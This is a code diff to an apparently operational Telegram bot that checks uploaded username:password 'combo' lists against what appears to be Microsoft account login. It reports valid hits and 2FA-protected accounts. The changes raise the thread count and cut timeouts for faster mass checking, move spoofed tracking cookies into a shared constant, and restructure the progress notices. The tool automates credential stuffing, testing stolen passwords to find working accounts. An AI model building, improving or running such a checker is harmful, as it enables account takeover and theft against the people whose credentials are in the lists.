@@ -22,17 +22,17 @@ ALLOWED_CHAT_ID_RAW = (os.getenv("ALLOWED_CHAT_ID") or "1288659295").strip()
 ALLOWED_CHAT_ID = int(ALLOWED_CHAT_ID_RAW) if ALLOWED_CHAT_ID_RAW.lstrip("-").isdigit() else None
 
 try:
-    THREADS = max(1, min(int((os.getenv("THREADS") or "5").strip()), 20))
+    THREADS = max(2, min(int((os.getenv("THREADS") or "10").strip()), 25))
 except ValueError:
-    THREADS = 5
+    THREADS = 10
 
-TIMEOUT = 15
+TIMEOUT = 10
 
 BASE_DIR = os.path.dirname(os.path.abspath(__file__))
 TEMP_DIR = os.path.join(BASE_DIR, "bot_files")
 os.makedirs(TEMP_DIR, exist_ok=True)
 
-bot = telebot.TeleBot(BOT_TOKEN, parse_mode="HTML")
+bot = telebot.TeleBot(BOT_TOKEN, parse_mode="HTML", threaded=True)
 
 ACTIVE_SCANS = set()
 ACTIVE_SCANS_LOCK = threading.Lock()
@@ -42,6 +42,11 @@ USER_AGENT = (
     "AppleWebKit/537.36 (KHTML, like Gecko) "
     "Chrome/125.0.0.0 Safari/537.36 Edg/125.0.0.0"
 )
+
+BASE_COOKIES = {
+    "MSPOK": "$uuid-175ae920-bd12-4d7c-ad6d-9b92a6818f89",
+    "MSFPC": "GUID=09547181a6984b52ad37278edb4b6ee6&HASH=0954&LV=202405&V=4&LU=1714868413949",
+}
 
 
 def log_msg(tag: str, target: str, info: str) -> None:
@@ -160,10 +165,7 @@ def check_single_account(username: str, password: str):
         "User-Agent": USER_AGENT,
         "Accept-Language": "en-US,en;q=0.9",
     })
-    session.cookies.update({
-        "MSPOK": "$uuid-175ae920-bd12-4d7c-ad6d-9b92a6818f89",
-        "MSFPC": "GUID=09547181a6984b52ad37278edb4b6ee6&HASH=0954&LV=202405&V=4&LU=1714868413949",
-    })
+    session.cookies.update(BASE_COOKIES)
 
     us_enc = urllib.parse.quote(username)
     ps_enc = urllib.parse.quote(password)
@@ -303,28 +305,44 @@ def delete_message_safe(chat_id: int, message_id) -> None:
         pass
 
 
-def run_scan_job(chat_id: int, combos, status_msg_id=None):
+def run_scan_job(chat_id: int, combos, reply_to_msg_id=None):
     total = len(combos)
     lock = threading.Lock()
     stats = {"hits": 0, "bad": 0, "two_fa": 0, "errors": 0, "checked": 0}
     hit_lines = []
 
     done_event = threading.Event()
-    progress_msg_id = None
+    status_holder = {"status_msg_id": None, "progress_msg_id": None}
 
-    if total > 15:
+    def send_initial_notices():
         try:
-            p_msg = bot.send_message(
-                chat_id,
-                f"⏳ جاري الفحص: <b>0/{total}</b>\n💎 Hits: 0 | ❌ Bad: 0 | ⚠️ Errors: 0",
-            )
-            progress_msg_id = p_msg.message_id
+            if reply_to_msg_id is not None:
+                s_msg = bot.send_message(
+                    chat_id,
+                    f"🚀 تم استلام <b>{total}</b> كومبو، جاري الفحص...",
+                    reply_to_message_id=reply_to_msg_id,
+                )
+                status_holder["status_msg_id"] = getattr(s_msg, "message_id", None)
         except Exception:
-            progress_msg_id = None
+            pass
+
+        if total > 15 and not done_event.is_set():
+            try:
+                p_msg = bot.send_message(
+                    chat_id,
+                    f"⏳ جاري الفحص: <b>0/{total}</b>\n💎 Hits: 0 | ❌ Bad: 0 | ⚠️ Errors: 0",
+                )
+                status_holder["progress_msg_id"] = getattr(p_msg, "message_id", None)
+            except Exception:
+                pass
+
+    notice_thread = threading.Thread(target=send_initial_notices, daemon=True)
+    notice_thread.start()
 
     def progress_updater():
         while not done_event.wait(8):
-            if progress_msg_id is None:
+            p_id = status_holder["progress_msg_id"]
+            if p_id is None:
                 continue
             with lock:
                 c_now = stats["checked"]
@@ -335,13 +353,13 @@ def run_scan_job(chat_id: int, combos, status_msg_id=None):
                 bot.edit_message_text(
                     f"⏳ جاري الفحص: <b>{c_now}/{total}</b>\n💎 Hits: {h_now} | ❌ Bad: {b_now} | ⚠️ Errors: {e_now}",
                     chat_id,
-                    progress_msg_id,
+                    p_id,
                 )
             except Exception:
                 pass
 
     updater_thread = None
-    if progress_msg_id is not None:
+    if total > 15:
         updater_thread = threading.Thread(target=progress_updater, daemon=True)
         updater_thread.start()
 
@@ -380,10 +398,11 @@ def run_scan_job(chat_id: int, combos, status_msg_id=None):
                 pass
     finally:
         done_event.set()
+        notice_thread.join(timeout=2)
         if updater_thread is not None:
             updater_thread.join(timeout=2)
-        delete_message_safe(chat_id, progress_msg_id)
-        delete_message_safe(chat_id, status_msg_id)
+        delete_message_safe(chat_id, status_holder["progress_msg_id"])
+        delete_message_safe(chat_id, status_holder["status_msg_id"])
         with ACTIVE_SCANS_LOCK:
             ACTIVE_SCANS.discard(chat_id)
 
@@ -451,15 +470,9 @@ def handle_document(message):
             ACTIVE_SCANS.add(message.chat.id)
 
         try:
-            status_msg = bot.reply_to(message, f"🚀 تم استلام <b>{len(combos)}</b> كومبو، جاري الفحص...")
-            status_msg_id = getattr(status_msg, "message_id", None)
-        except Exception:
-            status_msg_id = None
-
-        try:
             threading.Thread(
                 target=run_scan_job,
-                args=(message.chat.id, combos, status_msg_id),
+                args=(message.chat.id, combos, getattr(message, "message_id", None)),
                 daemon=True,
             ).start()
         except Exception:
